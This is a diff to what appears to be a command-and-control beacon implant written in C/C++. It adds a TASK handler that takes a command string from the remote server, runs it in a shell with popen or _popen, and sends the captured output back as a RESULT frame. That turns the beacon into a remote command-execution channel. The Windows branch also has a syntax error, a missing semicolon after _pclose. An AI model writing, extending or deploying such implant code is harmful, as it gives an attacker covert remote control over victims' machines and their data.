@@ -7,6 +7,7 @@
 #ifdef _WIN32
     #include <winsock2.h>
     #include <ws2tcpip.h> //windows inet_pton()
+    #include <windows.h>
 #else
     #include <arpa/inet.h>
     #include <sys/socket.h>
@@ -198,9 +199,50 @@ void beacon_loop(){
             printf("[*] NOOP received, going back to bed %ds\n", BEACON_SLEEP);
             break;
         case MsgType::TASK:
+        {
             //resp_buf contains the command , resp_len contains the length of the command
-            printf("[*] TASK received (%u bytes)- not yet implemented\n", resp_len);
+            //not null terminated- copy it into a local buffer and add \0
+            char cmd[512] = {0};
+            uint32_t copy_len = resp_len < sizeof(cmd) - 1 ? resp_len : sizeof(cmd) - 1;
+            memcpy(cmd, resp_buf, copy_len);
+            cmd[copy_len] = '\0'; //null terminateso popen can use it
+            printf("[*] Executing: %s\n", cmd);
+
+            //popen() - runs cmd in a shell,returns a FILE* to read stdout from "r" = open for reading (we read the command's output)
+            //on Windows this would be _popen(cmd, "r");
+#ifdef _WIN32
+            FILE* pipe = _popen(cmd ,"r");
+#else
+            FILE* pipe = popen(cmd, "r");
+#endif
+            if(!pipe){
+                //popen failed - send an error string back as the result
+                const char* err  = "popen() failed";
+                send_frame(sock, MsgType::RESULT, err, (uint32_t)strlen(err));
+                break;
+            }
+            //Read all output from the command into the buffer
+            //commands can produce more than one fread chunk - loop until End of file
+            char output[4096] = {0};
+            size_t total = 0;
+            size_t chunk;
+
+            while ((chunk = fread(output + total/*write into output at current offset*/, 1 /*element size = 1 byte*/, sizeof(output) - total - 1/*space remaining*/, pipe)) > 0)
+            {
+                total += chunk;
+                if(total >= sizeof(output) - 1) break; //buffer full
+            }
+#ifdef _WIN32
+            _pclose(pipe)
+#else   
+            pclose(pipe); //waits for the command to finish, closes the pipe
+#endif
+            printf("[*] Sending result (%zu bytes)\n", total);
+            //send the output back as a RESULT frame
+            //If total == 0, the command produced no output - send empty result
+            send_frame(sock, MsgType::RESULT, output, (uint32_t)total);
             break;
+        }
         default:
             printf("[!] Unknown message type: 0x%02x\n", (uint8_t)resp_type);
             break;
